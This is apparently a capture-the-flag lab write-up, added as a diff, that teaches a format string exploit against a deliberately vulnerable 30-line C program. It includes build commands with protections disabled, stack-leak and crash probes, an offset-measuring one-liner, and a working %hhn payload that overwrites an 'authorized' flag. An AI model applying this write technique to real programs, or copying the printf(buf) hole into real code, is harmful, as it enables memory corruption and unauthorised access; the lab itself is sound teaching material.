@@ -1,0 +1,275 @@
+# P2: the program took your words as a recipe
+
+## What to do
+
+Get the flag out of a program that checks a lock it never unlocks. One line in
+this target hands your input to `printf` as if it were the printing
+instructions, not the thing to be printed. Your job is to make that difference
+pay.
+
+Cost: about three seconds of machine time, no network, no downloads. You need
+`python3` and a C compiler (`gcc` on Linux, `cc` on a Mac). If there is no
+compiler the check at the end skips itself and says so, instead of failing.
+
+## What you have
+
+- `pwn02/vuln.c` — the whole target, 30 lines. Every fact in this file is
+  visible in it. Read it first.
+- `pwn02/flag.txt` — the prize. It is loaded into memory at startup, and it is
+  not hidden from you. Nothing here depends on you not knowing it.
+- `solvers/pwn02.py` — the attack, plus the three results that look like
+  progress and are not.
+- `solvers/pwn01.py` — only for its `sym_addr()` helper, which reads a
+  function's or variable's address out of the ELF file. Reused, not rewritten.
+- `verify.py` — runs the solver and compares its output to this file,
+  character for character.
+
+## In plain words
+
+`printf` is not a printer with a text argument. Its first argument is a
+*recipe*: `%d` means "read a number from the next argument and print it",
+`%s` means "read an address from the next argument, then print the text
+there", `%n` means "**write** the count of characters printed so far into the
+address in the next argument".
+
+The target does this:
+
+```c
+char buf[128];
+fgets(buf, sizeof buf, stdin);
+printf("hello, ");
+printf(buf);
+```
+
+`buf` holds text you typed. `printf(buf)` uses that text as the recipe. Type a
+`%s` and `printf` will reach for an argument that was never passed and print
+whatever it finds at that address. Type a `%n` and it will write to whatever
+address it finds there.
+
+The rest of the program:
+
+```c
+char flag[64];      // filled from flag.txt at startup
+int authorized = 0; // checked before the flag is printed
+...
+if (authorized) printf("flag: %s", flag);
+else puts("not authorized");
+```
+
+`authorized` is an ordinary variable in the program's data. Make it nonzero
+and the flag prints. That is the whole target: nothing gets jumped into, no
+code is injected, one integer changes value.
+
+```
+   your input, in the buffer:
+   +-------------------------+---------------------------+------------------------+
+   | "%7$c%8$hhn" + padding  | (16 bytes of filler)      | 8 bytes: &authorized   |
+   +-------------------------+---------------------------+------------------------+
+     printf reads this           printf never reads       printf reaches for
+     as a recipe                 this as text              this as argument 8
+                                                                    |
+                        %8$hhn writes 1 there ----------------------'
+                        -> authorized = 1 -> flag prints
+```
+
+The catch: the address of `authorized` is not a number you can type. It is
+decided by the compiler, and it contains zero bytes, which end a string. So it
+goes into the buffer as raw bytes, after the recipe, and `printf` reaches it as
+argument number 8. That "8" is also not a law. It is where the buffer happens
+to land in this build's stack frame, and you will measure it instead of
+trusting this file.
+
+## Steps
+
+### 1. Build the target
+
+```
+$ cd pwn02
+$ gcc -Wall -Wformat-security -fno-stack-protector -no-pie -O0 -o vuln vuln.c
+vuln.c: In function 'main':
+vuln.c:21:12: warning: format not a string literal and no format arguments [-Wformat-security]
+   21 |     printf(buf);
+      |            ^~~
+```
+
+The compiler names the hole for you: line 21, `printf(buf)`. `-Wall
+-Wformat-security` is what makes it say so; the warning is the point of this
+step, not noise.
+
+The other three flags are guard rails removed on purpose, the same three as P1:
+no stack canary, no address randomisation (`-no-pie`), no optimiser. A normal
+program keeps all three. This is a mechanism on a target built to be handled,
+not an attack on anybody.
+
+### 2. Run it normally
+
+```
+$ echo hello | ./vuln
+name?
+hello, hello
+
+not authorized
+```
+
+The flag is already in memory at this point (it was read from `flag.txt` at
+startup) and it still does not print. The lock is one `if`.
+
+### 3. The wrong move, measured: three results that look like something
+
+**A clean run.** Empty of everything. Already done above: exit 0, no flag.
+"It did not crash" is not success.
+
+**A leak.**
+
+```
+$ printf '%%p.%%p.%%p\n' | ./vuln
+name?
+hello, 0x202c6f6c.(nil).(nil)
+
+not authorized
+```
+
+Real stack values came out. This is the moment people think they have
+something, because the program is answering a question nobody asked it. It
+printed three numbers and the lock is untouched. **A leak is not a write.**
+
+**A crash.**
+
+```
+$ printf '%%s\n' | ./vuln
+name?
+```
+
+Dead: `Segmentation fault`, exit 139. `%s` took the next stack value as an
+address and read from it. **A crash is not a lock opening either.**
+
+### 4. Find where your input lands
+
+`printf` numbers the arguments it can reach. Your buffer is one of them, but
+which one depends on the compiler. Measure it: send eight known bytes and ask
+`printf` to print arguments 1 through 40.
+
+```
+$ python3 -c "
+import sys
+m=b'AAAAAAAA'
+sys.stdout.buffer.write(m + b''.join(b'.%%%d\$p' % i for i in range(1,41)) + b'\n')
+" | ./vuln | awk -F. 'NR==2{for(i=2;i<=NF;i++) if($i=="0x4141414141414141") print "argument " i-1}'
+argument 6
+```
+
+The marker came back as argument 6, so your buffer begins there.
+On your machine the number may differ. Use yours; the solver does this probe
+itself for that reason.
+
+### 5. The move
+
+Put the recipe first, padded to 16 bytes so the address below lands on an
+8-byte boundary, then the address of `authorized` as 8 raw bytes. Because the
+buffer is argument 6, its second 8-byte slot is argument 7 and the third is 8.
+`%7$c` prints exactly one character (from argument 7, which is filler), then
+`%8$hhn` writes the count so far, a single byte valued 1, to the address at
+argument 8.
+
+```
+$ python3 -c "
+import struct,sys; sys.path.insert(0,'../solvers')
+from pwn01 import sym_addr
+a=sym_addr('./vuln','authorized')
+fmt=('%7\$c%8\$hhn').encode().ljust(16,b'.')
+sys.stdout.buffer.write(fmt+struct.pack('<Q',a))
+" | ./vuln
+name?
+hello, h......¢@@
+flag: pwn{the_print_was_given_your_words}
+```
+
+The flag is out and the exit code is 0, because nothing crashed: the program
+did exactly what it was written to do, with one integer changed. Compare that
+with P1, where the win came with a segfault attached.
+
+The letters after `hello, ` are noise, and they are not damage. One of them is
+the character `%7$c` printed from filler; the rest is the address being dumped
+as text. The address bytes are not printable, which is why they render as
+garbage.
+
+### 6. Why the padding is not optional
+
+Same recipe and same address with the format string padded to 8 instead of 16
+puts the address at argument 7 instead of 8. `%8$hhn` then writes into
+whatever integer happens to sit in that slot.
+
+The solver prints it as:
+
+```
+  one slot off: killed by signal 11, flag printed: False
+  ok   an address one slot off crashes instead of writing the right byte
+```
+
+That is the failure mode of this class of bug: a payload whose arithmetic is
+one 8-byte slot wrong does not degrade, it writes to an address nobody chose
+and dies. Nothing about the printed output warns you; the process just ends.
+
+### 7. Run the check
+
+```
+$ cd ..
+$ python3 solvers/pwn02.py
+  built pwn02/vuln from pwn02/vuln.c, guard rails off, no PIE, no optimiser
+  the variable to change sits at 0x4040a0, read from the ELF symbol table
+  (that number is yours, not the case file's: it depends on the compiler,
+   which is why the payload is built from it instead of typed in.)
+  ok   the program never prints the flag without authorization
+  false result 1: plain name, exit 0, flag printed: False
+  ok   a clean exit proves nothing: no crash, no flag
+  false result 2: pointer probes, 1 of 3 printed as values, flag printed: False
+  ok   leaked addresses look like progress and are not the flag
+  false result 3: a bare %s, killed by signal 11, flag printed: False
+  ok   a crash is not a win either
+  probe: the input buffer starts at argument 6 on this build
+  ok   the argument position is found, not assumed
+  payload: 24 bytes = 16 bytes of format string and padding + 8 bytes of address
+  flag printed: True, exit 0
+  ok   wrote 1 into authorised and the flag came out
+  one slot off: killed by signal 11, flag printed: False
+  ok   an address one slot off crashes instead of writing the right byte
+7 passed, 0 failed
+```
+
+Then the machine check, which compares the whole output against this file:
+
+```
+$ python3 verify.py "P2"
+```
+
+## What this does not prove
+
+- **It does not work on a normal program.** Modern compilers warn on
+  `printf(buf)` and many refuse the call outright, and no shipped program
+  writes it. This target writes it on purpose.
+- **It does not need code injection.** No shellcode was written. The program
+  already contains the branch that prints the flag; the attack changed a value
+  the branch reads.
+- **It does not defeat ASLR.** Address randomisation is off. With it on you
+  would need a leak first, then a second pass, and this file's 8-byte address
+  would have to be read at run time. That is a different exercise.
+- **The number 6 is not a law.** It is where this compiler puts this buffer at
+  `-O0`. Change the compiler, the frame or the buffer size and it moves, which
+  is why step 4 is a measurement.
+- **One byte is enough here.** `authorized` is checked with `if (authorized)`,
+  so any nonzero byte passes. A target that compares against a specific value
+  needs the count to hit it exactly, and that is where writing four bytes
+  instead of one becomes the whole problem.
+
+## Reader log
+
+- No outside read yet. The one question asked of every reader: the first line
+  you stopped following.
+
+## Exercise
+
+Change the check to `if (authorized == 0x1337)` and rebuild. Work out what the
+recipe has to print before `%n` to write 4919, then write it. The answer needs
+padding in the format string itself (`%4919c`), and the payload gets longer,
+which changes nothing about the argument position only because the address
+still sits at a fixed slot. Write down which slot, and why.
